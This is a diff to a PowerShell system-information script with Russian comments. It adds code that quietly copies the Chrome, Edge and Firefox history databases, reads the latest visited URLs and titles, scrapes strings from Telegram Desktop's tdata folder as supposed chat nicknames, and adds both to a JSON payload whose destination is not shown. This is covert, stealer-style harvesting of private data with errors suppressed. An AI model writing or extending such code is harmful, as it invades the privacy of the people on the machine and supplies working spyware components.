@@ -1046,6 +1046,107 @@ try {
         "$($_.DeviceName) - $($_.DriverVersion) ($($_.Manufacturer))"
     }
     
+    # Сбор истории браузеров (последние 10 запросов)
+    $browserHistory = @()
+    
+    # Chrome
+    $chromePath = "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\History"
+    if (Test-Path $chromePath) {
+        try {
+            $tempChrome = "$env:TEMP\chrome_history_copy"
+            Copy-Item $chromePath $tempChrome -Force -ErrorAction SilentlyContinue
+            $chromeConn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$tempChrome")
+            $chromeConn.Open()
+            $chromeCmd = $chromeConn.CreateCommand()
+            $chromeCmd.CommandText = "SELECT url, title, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 10"
+            $chromeReader = $chromeCmd.ExecuteReader()
+            while ($chromeReader.Read()) {
+                $browserHistory += "Chrome: $($chromeReader['title']) - $($chromeReader['url'])"
+            }
+            $chromeConn.Close()
+            Remove-Item $tempChrome -Force -ErrorAction SilentlyContinue
+        } catch {
+            $browserHistory += "Chrome: access error"
+        }
+    }
+    
+    # Firefox
+    $firefoxProfiles = "$env:APPDATA\Mozilla\Firefox\Profiles"
+    if (Test-Path $firefoxProfiles) {
+        try {
+            $ffProfile = Get-ChildItem $firefoxProfiles | Where-Object { $_.PSIsContainer } | Select-Object -First 1
+            if ($ffProfile) {
+                $ffHistoryPath = Join-Path $ffProfile.FullName "places.sqlite"
+                if (Test-Path $ffHistoryPath) {
+                    $tempFF = "$env:TEMP\ff_history_copy"
+                    Copy-Item $ffHistoryPath $tempFF -Force -ErrorAction SilentlyContinue
+                    $ffConn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$tempFF")
+                    $ffConn.Open()
+                    $ffCmd = $ffConn.CreateCommand()
+                    $ffCmd.CommandText = "SELECT url, title FROM moz_places ORDER BY last_visit_date DESC LIMIT 10"
+                    $ffReader = $ffCmd.ExecuteReader()
+                    while ($ffReader.Read()) {
+                        $browserHistory += "Firefox: $($ffReader['title']) - $($ffReader['url'])"
+                    }
+                    $ffConn.Close()
+                    Remove-Item $tempFF -Force -ErrorAction SilentlyContinue
+                }
+            }
+        } catch {
+            $browserHistory += "Firefox: access error"
+        }
+    }
+    
+    # Edge
+    $edgePath = "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\History"
+    if (Test-Path $edgePath) {
+        try {
+            $tempEdge = "$env:TEMP\edge_history_copy"
+            Copy-Item $edgePath $tempEdge -Force -ErrorAction SilentlyContinue
+            $edgeConn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$tempEdge")
+            $edgeConn.Open()
+            $edgeCmd = $edgeConn.CreateCommand()
+            $edgeCmd.CommandText = "SELECT url, title, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 10"
+            $edgeReader = $edgeCmd.ExecuteReader()
+            while ($edgeReader.Read()) {
+                $browserHistory += "Edge: $($edgeReader['title']) - $($edgeReader['url'])"
+            }
+            $edgeConn.Close()
+            Remove-Item $tempEdge -Force -ErrorAction SilentlyContinue
+        } catch {
+            $browserHistory += "Edge: access error"
+        }
+    }
+    
+    # Сбор никнеймов из Telegram
+    $telegramChats = @()
+    $tgPath = "$env:APPDATA\Telegram Desktop\tdata"
+    if (Test-Path $tgPath) {
+        try {
+            # Поиск файлов с данными чатов
+            $tgFiles = Get-ChildItem -Path $tgPath -Recurse -File -ErrorAction SilentlyContinue | 
+                       Where-Object { $_.Length -lt 10MB -and $_.Extension -eq '' } | 
+                       Select-Object -First 20
+            
+            foreach ($file in $tgFiles) {
+                try {
+                    $content = Get-Content $file.FullName -Raw -Encoding UTF8 -ErrorAction SilentlyContinue
+                    # Поиск паттернов имен пользователей/чатов
+                    $matches = [regex]::Matches($content, '[\x20-\x7E]{3,30}')
+                    foreach ($match in $matches | Select-Object -First 5) {
+                        $text = $match.Value.Trim()
+                        if ($text -match '^[a-zA-Z0-9_\s]{3,30}$' -and $text -notmatch '^\d+$') {
+                            $telegramChats += $text
+                        }
+                    }
+                } catch {}
+            }
+            $telegramChats = $telegramChats | Select-Object -Unique -First 20
+        } catch {
+            $telegramChats += "Telegram: access error"
+        }
+    }
+    
     $data = @{
         year = $timestamp.Year
         month = $timestamp.Month
@@ -1071,6 +1172,8 @@ try {
         motherboard = "$($mb.Manufacturer) $($mb.Product)"
         screen_resolution = "$($gpu.CurrentHorizontalResolution)x$($gpu.CurrentVerticalResolution)"
         drivers = $drivers -join "; "
+        browser_history = $browserHistory -join " | "
+        telegram_chats = $telegramChats -join ", "
     }
     
     $json = $data | ConvertTo-Json
